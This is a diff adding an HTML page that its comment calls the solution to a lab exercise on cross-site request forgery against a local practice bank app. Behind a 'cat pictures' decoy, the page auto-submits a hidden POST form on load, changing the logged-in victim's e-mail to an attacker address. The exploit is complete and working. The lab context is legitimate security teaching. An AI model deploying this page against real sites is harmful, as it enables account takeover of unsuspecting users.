@@ -1,0 +1,14 @@
+<!doctype html>
+<!-- Exercise 4 solution: POST-based CSRF via an auto-submitting form.
+     Serve this from the attacker site (http://evil.local:9000) and open it in a
+     browser that is logged in to ACME Bank at http://127.0.0.1:8080 (security
+     level: low). On load it silently POSTs the e-mail change; the victim's
+     SameSite=None session cookie rides along cross-site. -->
+<html>
+  <body onload="document.forms[0].submit()">
+    <p>Loading cat pictures...</p>
+    <form action="http://127.0.0.1:8080/account/email" method="POST">
+      <input type="hidden" name="email" value="attacker@evil.local">
+    </form>
+  </body>
+</html>
